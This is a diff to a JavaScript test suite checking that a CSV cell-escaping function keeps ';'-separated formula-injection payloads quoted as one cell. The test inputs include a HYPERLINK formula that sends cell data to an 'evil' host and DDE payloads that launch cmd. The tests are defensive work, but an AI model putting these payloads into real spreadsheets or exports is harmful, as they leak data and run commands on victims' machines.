@@ -72,8 +72,7 @@ describe('csvCell formula payloads', () => {
     expect(csvCell(input)).toBe(expected);
   });
 
-  // Excel in locales whose list separator is ";" (de, fr, nl, ...) splits an unquoted field on ";",
-  // so the part after it would start a new cell. Quoted, it stays one cell.
+  // In locales whose list separator is ";" (de, fr, nl), Excel splits an unquoted field there.
   test.each([['Laptop;=HYPERLINK("http://evil/?"&A1;"click")'], ['x;@SUM(1+1)*cmd|"/C calc"!A0'], ["x;=cmd|' /C calc'!A0"], ['x;+1'], ['x;-1+1']])(
     'a ";"-separated payload %j stays inside one quoted cell',
     (input) => {
